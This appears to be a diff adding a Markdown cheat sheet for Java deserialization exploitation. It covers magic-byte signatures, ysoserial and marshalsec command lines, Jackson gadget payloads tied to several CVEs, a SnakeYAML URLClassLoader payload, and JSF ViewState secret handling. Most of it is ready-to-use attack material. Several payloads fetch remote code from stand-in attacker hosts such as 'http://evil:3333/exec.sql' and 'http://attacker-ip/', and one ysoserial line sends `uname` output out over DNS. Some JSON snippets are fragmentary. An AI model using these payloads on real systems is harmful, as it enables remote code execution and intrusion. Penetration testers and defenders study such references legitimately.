@@ -1,0 +1,86 @@
+* `"AC ED 00 05"` in Hex
+    * `AC ED`: STREAM_MAGIC. Specifies that this is a serialization protocol.
+    * `00 05`: STREAM_VERSION. The serialization version.
+* `"rO0"` in Base64
+* `Content-Type` = "application/x-java-serialized-object"
+* `"H4sIAAAAAAAAAJ"` in gzip(base64)
+[frohoff/ysoserial](https://github.com/frohoff/ysoserial) : A proof-of-concept tool for generating payloads that exploit unsafe Java object deserialization.
+java -jar ysoserial.jar CommonsCollections1 calc.exe > commonpayload.bin
+java -jar ysoserial.jar Groovy1 calc.exe > groovypayload.bin
+java -jar ysoserial.jar Groovy1 'ping 127.0.0.1' > payload.bin
+java -jar ysoserial.jar Jdk7u21 bash -c 'nslookup `uname`.[redacted]' | gzip | base64
+**List of payloads included in ysoserial:**
+  java -jar ysoserial.jar URLDNS http://xx.yy > yss_base.bin
+  python deserek.py yss_base.bin --format python > yss_url.py
+  python yss_url.py yss_new.bin
+  java -cp JavaSerializationTestSuite DeSerial yss_new.bin
+  $ java -cp marshalsec.jar marshalsec.<Marshaller> [-a] [-v] [-t] [<gadget_type> [<arguments...>]]
+  $ java -cp marshalsec.jar marshalsec.JsonIO Groovy "cmd" "/c" "calc"
+  $ java -cp marshalsec.jar marshalsec.jndi.LDAPRefServer http://localhost:8000\#exploit.JNDIExploit 1389
+  // -a - generates/tests all payloads for that marshaller
+  // -t - runs in test mode, unmarshalling the generated payloads after generating them.
+  // -v - verbose mode, e.g. also shows the generated payload in test mode.
+  // gadget_type - Identifier of a specific gadget, if left out will display the available ones for that specific marshaller.
+  // arguments - Gadget specific arguments
+Payload generators for the following marshallers are included:
+Multiple libraries can be used to handle JSON in Java.
+**Jackson**:
+Jackson is a popular Java library used for working with JSON (JavaScript Object Notation) data.
+Jackson-databind supports Polymorphic Type Handling (PTH), formerly known as "Polymorphic Deserialization", which is disabled by default.
+To determine if the backend is using Jackson, the most common technique is to send an invalid JSON and inspect the error message. Look for references to either of those:
+Validation failed: Unhandled Java exception: com.fasterxml.jackson.databind.exc.MismatchedInputException: Unexpected token (START_OBJECT), expected START_ARRAY: need JSON Array to contain As.WRAPPER_ARRAY type information for class java.lang.Object
+* com.fasterxml.jackson.databind
+* org.codehaus.jackson.map
+**Exploitation**:
+* **CVE-2017-7525**
+  {
+    "param": [
+      "com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl",
+      {
+        "transletBytecodes": [
+          "yv66v[JAVA_CLASS_B64_ENCODED]AIAEw=="
+        ],
+        "transletName": "a.b",
+        "outputProperties": {}
+      }
+  }
+* **CVE-2017-17485**
+      "org.springframework.context.support.FileSystemXmlApplicationContext",
+      "http://evil/spel.xml"
+* **CVE-2019-12384**
+  [
+    "ch.qos.logback.core.db.DriverManagerConnectionSource", 
+    {
+      "url":"jdbc:h2:mem:;TRACE_LEVEL_SYSTEM_OUT=3;INIT=RUNSCRIPT FROM 'http://localhost:8000/inject.sql'"
+  ]
+* **CVE-2020-36180**
+    "org.apache.commons.dbcp2.cpdsadapter.DriverAdapterCPDS",
+      "url":"jdbc:h2:mem:;TRACE_LEVEL_SYSTEM_OUT=3;INIT=RUNSCRIPT FROM 'http://evil:3333/exec.sql'"
+* **CVE-2020-9548**
+    [
+      "br.com.anteros.dbcp.AnterosDBCPConfig",
+        "healthCheckRegistry": "ldap://{{interactsh-url}}"
+**SnakeYAML**:
+SnakeYAML is a popular Java-based library used for parsing and emitting YAML (YAML Ain't Markup Language) data. It provides an easy-to-use API for working with YAML, a human-readable data serialization standard commonly used for configuration files and data exchange.
+!!javax.script.ScriptEngineManager [
+  !!java.net.URLClassLoader [[
+    !!java.net.URL ["http://attacker-ip/"]
+  ]]
+]
+In Java, ViewState refers to the mechanism used by frameworks like JavaServer Faces (JSF) to maintain the state of UI components between HTTP requests in web applications. There are 2 major implementations:
+* Oracle Mojarra (JSF reference implementation)
+* Apache MyFaces
+**Tools**:
+The `javax.faces.STATE_SAVING_METHOD` is a configuration parameter in JavaServer Faces (JSF). It specifies how the framework should save the state of a component tree (the structure and data of UI components on a page) between HTTP requests.
+The storage method can also be inferred from the viewstate representation in the HTML body.
+* **Server side** storage: `value="-XXX:-XXXX"`
+* **Client side** storage: `base64 + gzip + Java Object`
+By default MyFaces uses DES as encryption algorithm and HMAC-SHA1 to authenticate the ViewState. It is possible and recommended to configure more recent algorithms like AES and HMAC-SHA256.
+Supported encryption methods are BlowFish, 3DES, AES and are defined by a context parameter.
+The value of these parameters and their secrets can be found inside these XML clauses.
+<param-name>org.apache.myfaces.MAC_ALGORITHM</param-name>   
+<param-name>org.apache.myfaces.SECRET</param-name>   
+<param-name>org.apache.myfaces.MAC_SECRET</param-name>
+Common secrets from the [documentation](https://cwiki.apache.org/confluence/display/MYFACES2/Secure+Your+Application).
+* **Encryption**: Data -> encrypt -> hmac_sha1_sign -> b64_encode -> url_encode -> ViewState
+* **Decryption**: ViewState -> url_decode -> b64_decode -> hmac_sha1_unsign -> decrypt -> Data
